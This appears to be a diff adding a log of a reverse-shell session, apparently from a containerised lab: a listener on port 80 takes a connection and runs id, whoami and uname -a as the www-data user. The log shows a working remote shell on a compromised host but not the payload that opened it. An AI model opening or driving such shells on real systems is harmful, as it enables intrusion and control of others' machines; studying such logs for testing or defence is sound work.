@@ -1,0 +1,17 @@
+[+] Listening on 0.0.0.0:80
+[+] Connection from ('172.18.0.2', 37916)
+[+] Sending: id
+bash: cannot set terminal process group (1): Inappropriate ioctl for device
+bash: no job control in this shell
+bash: /root/.bashrc: Permission denied
+www-data@6300c71c2f5b:/app$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data),0(root)
+www-data@6300c71c2f5b:/app$ 
+[+] Sending: whoami
+whoami
+www-data
+www-data@6300c71c2f5b:/app$ 
+[+] Sending: uname -a
+uname -a
+Linux 6300c71c2f5b 6.18.12+kali-amd64 #1 SMP PREEMPT_DYNAMIC Kali 6.18.12-1kali1 (2026-02-25) x86_64 GNU/Linux
+www-data@6300c71c2f5b:/app$ 
